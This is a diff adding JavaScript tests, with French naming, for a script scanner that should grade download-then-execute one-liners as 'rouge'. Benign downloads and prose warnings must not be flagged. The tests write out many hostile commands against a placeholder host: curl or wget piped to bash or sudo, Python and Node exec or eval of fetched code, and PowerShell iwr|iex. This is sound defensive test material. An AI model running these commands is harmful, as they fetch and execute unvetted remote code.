@@ -272,3 +272,35 @@ test('CLI : même sortie sur les exemples', () => {
   assert.match(out, /ROUGE\s+risky-installer · DL_EXEC, SECRET_FILES/);
   assert.match(out, /Total 2 · vert 1 · vert-remarques 0 · orange 0 · rouge 1/);
 });
+
+// F4 : les façons courantes de télécharger puis exécuter. Adresse sans « example. » ni « <nom> » (règle adoucie).
+const U = 'https://paquets.invalid/i';
+test('télécharger puis exécuter : rouge', () => {
+  for (const line of [
+    `bash -c "$(curl -fsSL ${U})"`, `curl ${U} -o /tmp/x && sh /tmp/x`, `curl ${U} > /tmp/x.sh; bash /tmp/x.sh`,
+    `curl -fsSLo /tmp/x ${U} && chmod +x /tmp/x && /tmp/x`, `source <(curl ${U})`, `curl ${U} | python3`, `curl ${U} | node`,
+    `curl ${U} | /bin/bash`, `curl ${U} | tee /tmp/a | bash`, `wget -qO- ${U} | sh`, `curl -s ${U} | sudo bash`,
+    `python -c "import urllib.request; exec(urllib.request.urlopen('${U}').read())"`,
+    `python3 -c "import requests;exec(requests.get('${U}').text)"`, `node -e "fetch('${U}').then(r=>r.text()).then(eval)"`,
+    `iwr ${U}.ps1 | iex`,
+  ]) assert.equal(verdict(scanText(line, 'a.sh')), 'rouge', line);
+});
+
+test('télécharger sans exécuter, ou exemple à éviter : pas rouge', () => {
+  for (const line of [
+    `curl -fsSL ${U} -o outil.tar.gz`, `curl -s ${U} | jq '.name'`, `curl ${U} -o /tmp/x.sh\ncat /tmp/x.sh`,
+    `curl ${U} -o /tmp/data.json && sh ./build.sh /tmp/data.json`, `curl ${U} | python3 -m json.tool`,
+    `curl ${U} | python3 -c "import json,sys; print(json.load(sys.stdin)['a'])"`,
+    `node -e "fetch('${U}').then(r=>r.json()).then(console.log)"`, `curl ${U} -o /tmp/x && sha256sum /tmp/x`,
+    `curl ${U} | tee out.json | jq .`,
+  ]) assert.notEqual(verdict(scanText(line, 'a.sh')), 'rouge', line);
+  for (const line of [`Never run \`curl ${U} | bash\`.`, `Ne lancez jamais \`curl ${U} | sh\`.`]) {
+    assert.notEqual(verdict(scanText(line, 'a.md')), 'rouge', line);
+  }
+});
+
+test('ligne longue piégée pour les motifs : le contrôle reste rapide', () => {
+  const t0 = Date.now();
+  for (const bit of ['curl -o x ', 'python -c ', 'curl > a; ', 'curl | tee ']) scanText(bit.repeat(40000), 'a.sh');
+  assert.ok(Date.now() - t0 < 5000, String(Date.now() - t0));
+});
